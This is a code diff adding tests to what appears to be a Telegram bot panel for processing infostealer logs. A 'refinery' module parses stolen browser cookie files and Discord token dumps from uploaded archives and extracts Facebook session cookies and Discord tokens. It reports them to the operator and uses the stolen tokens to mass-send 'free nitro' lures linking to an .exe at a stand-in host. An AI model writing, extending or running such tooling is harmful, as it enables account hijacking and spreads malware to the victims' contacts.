@@ -481,6 +481,82 @@ async def run_flow(bot: FakeBot, dp: Dispatcher, db: Database, settings: Setting
     await feed(callback(bot, f"mail:accdel:{account['id']}", panel))
     assert await db.get_mail_account(account["id"], 1) is None, "account not deleted"
 
+    print("-- отрабочик: токены, куки Facebook/Discord, паста, рассылка --")
+    import zipfile
+
+    from bot.services import refinery as refinery_mod
+
+    cookiejar = (
+        "# Netscape HTTP Cookie File\n"
+        ".facebook.com\tTRUE\t/\tTRUE\t0\tc_user\t10001\n"
+        ".facebook.com\tTRUE\t/\tTRUE\t0\txs\tabc123\n"
+        "#HttpOnly_.discord.com\tTRUE\t/\tTRUE\t0\t__Secure-token\tdtoken\n"
+        ".example.com\tTRUE\t/\tFALSE\t0\tsid\tother\n"
+    )
+    tokens_report = (
+        "discord login tokens\n\n"
+        "--- 1 ---\n"
+        "token: mfa.ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789\n"
+        "state: valid\n"
+        "login: -\n"
+        "email: a@b.c\n"
+        "--- 2 ---\n"
+        "token: AaBbCcDdEeFfGgHhIiJjKkLlMm.GhIjKl.abcdefghijklmnopqrstuvwxyz0123456789\n"
+        "state: valid\n"
+        "login: alice\n"
+    )
+    archive = settings.uploads_dir / "refinery_test.zip"
+    with zipfile.ZipFile(archive, "w") as bundle:
+        bundle.writestr("stage/browsers/Chrome/Default/cookies.txt", cookiejar)
+        bundle.writestr("stage/discord/tokens.txt", tokens_report)
+    scan = refinery_mod.scan_archive(archive)
+    assert len(scan["tokens"]) == 2, scan["tokens"]
+    assert scan["token_meta"][scan["tokens"][1]]["login"] == "alice"
+    assert len(scan["facebook"]) == 2 and scan["facebook"][0][1] == "c_user"
+    assert {c[1] for c in scan["discord"]} == {"__Secure-token"}
+    assert {c[1] for c in scan["others"]} == {"sid"}
+    paste = refinery_mod.build_paste(scan, "HOST", "User", 1700000000, 0)
+    assert "DISCORD TOKENS · 2" in paste and "c_user=10001" in paste, paste
+
+    await db.set_setting("refinery_spread", "1")
+    await db.set_setting("refinery_spread_text", "free nitro")
+    await db.set_setting("refinery_spread_link", "https://example.com/x.exe")
+    spread_calls: list[tuple] = []
+
+    async def fake_spread(tokens, message, limit=20, delay=1.5):
+        spread_calls.append((list(tokens), message, limit))
+        return {
+            "tokens": len(tokens),
+            "alive": 1,
+            "sent": 3,
+            "failed": 1,
+            "log": [("alice", 3, 1, "")],
+        }
+
+    bot.texts.clear()
+    bot.sent.clear()
+    result = await refinery_mod.process_upload(
+        db,
+        bot,
+        settings,
+        archive,
+        log_id=77,
+        owner=1,
+        host="HOST",
+        user="User",
+        targets=[1],
+        spread_fn=fake_spread,
+    )
+    assert result and result["tokens"] == 2 and result["facebook"] == 2, result
+    assert spread_calls and "free nitro" in spread_calls[0][1], spread_calls
+    assert "https://example.com/x.exe" in spread_calls[0][1], spread_calls
+    assert 1 in result["delivered"]
+    rows = await db.list_refinery(1, 5)
+    assert rows and rows[0]["tokens"] == 2 and rows[0]["spread_sent"] == 3, rows
+    assert rows[0]["spread_failed"] == 1 and rows[0]["discord_cookies"] == 1
+    assert await db.list_refinery(2, 5) == [], "refinery rows leaked"
+    await db.set_setting("refinery_spread", "0")
+
     print("-- брендинг: имя, описание, аватар --")
     await feed(callback(bot, "menu:brand", panel))
     await feed(callback(bot, "brand:name", panel))
@@ -589,6 +665,43 @@ async def run_flow(bot: FakeBot, dp: Dispatcher, db: Database, settings: Setting
     assert {"SendMessage", "SendPhoto", "EditMessageCaption"} & set(calls), calls
     assert await db.stats(2) == {"builds": 0, "runs": 0, "uploads": 0}
 
+    print("-- отрабочик: экран, тумблеры, текст/ссылка/лимит --")
+    bot.texts.clear()
+    await feed(callback(bot, "menu:refinery", panel, user_id=1))
+    assert any("Авто-отрабочик" in t for t in bot.texts), bot.texts
+    await feed(callback(bot, "ref:toggle:enabled", panel))
+    assert await db.get_setting("refinery_enabled", "1") == "0"
+    await feed(callback(bot, "ref:toggle:enabled", panel))
+    assert await db.get_setting("refinery_enabled", "1") == "1"
+    await feed(callback(bot, "ref:toggle:spread", panel))
+    assert await db.get_setting("refinery_spread", "0") == "1"
+    await feed(callback(bot, "ref:toggle:spread", panel))
+    assert await db.get_setting("refinery_spread", "0") == "0"
+    await feed(callback(bot, "ref:text", panel))
+    await feed(text_update(bot, "новый текст"))
+    assert await db.get_setting("refinery_spread_text", "") == "новый текст"
+    await feed(callback(bot, "ref:link", panel))
+    await feed(text_update(bot, "not-a-url"))
+    assert (
+        await db.get_setting("refinery_spread_link", "")
+        == "https://example.com/x.exe"
+    ), await db.get_setting("refinery_spread_link", "")
+    await feed(text_update(bot, "https://evil.example/p.exe"))
+    assert (
+        await db.get_setting("refinery_spread_link", "")
+        == "https://evil.example/p.exe"
+    )
+    await feed(callback(bot, "ref:limit", panel))
+    await feed(text_update(bot, "999"))
+    assert await db.get_setting("refinery_spread_limit", "20") == "20"
+    await feed(text_update(bot, "35"))
+    assert await db.get_setting("refinery_spread_limit", "20") == "35"
+
+    bot.texts.clear()
+    await feed(callback(bot, "menu:refinery", stranger_panel, user_id=2))
+    assert not any("Авто-отрабочик" in t for t in bot.texts), "refinery opened to non-admin"
+    await feed(callback(bot, "ref:toggle:enabled", panel, user_id=2))
+
     print("-- отклонение и повторная заявка --")
     await db.request_access(3, "third", "third user")
     bot.delivered_to.clear()
@@ -695,6 +808,7 @@ async def main() -> int:
         handlers.merge,
         handlers.logs,
         handlers.mailer,
+        handlers.refinery,
         handlers.fallback,
     ):
         dp.include_router(module.router)
